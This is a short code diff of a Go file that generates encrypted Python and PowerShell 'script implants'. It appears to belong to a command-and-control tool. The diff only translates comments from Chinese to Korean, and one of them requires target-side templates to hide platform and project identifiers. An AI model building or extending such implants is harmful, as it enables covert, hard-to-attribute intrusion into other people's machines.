@@ -18,7 +18,7 @@ type PayloadParams struct {
 }
 
 // GeneratePayload renders one script implant. Supported: python (Linux/Unix，
-// 依赖 `cryptography`), powershell (PowerShell 7 / .NET AesGcm)。Bash is not
+// `cryptography`에 의존), powershell (PowerShell 7 / .NET AesGcm). Bash is not
 // emitted (no portable AEAD without extra binaries) — the API returns an error.
 func GeneratePayload(osName, format string, p PayloadParams) (string, error) {
 	if p.BaseURL == "" || p.PathToken == "" || p.PayloadToken == "" || p.Secret == "" {
@@ -76,7 +76,7 @@ func renderPowerShell(p PayloadParams) string {
 	).Replace(powerShellTemplate)
 }
 
-// 目标侧去标识：模板里不得出现平台名/内部域名/项目标识。
+// 대상 측 비식별화: 템플릿에 플랫폼명/내부 도메인/프로젝트 식별자가 나타나면 안 됨.
 const pythonTemplate = `import base64, getpass, hashlib, hmac, json, os, platform, socket, subprocess, sys, time, uuid
 try:
     from cryptography.hazmat.primitives.ciphers.aead import AESGCM
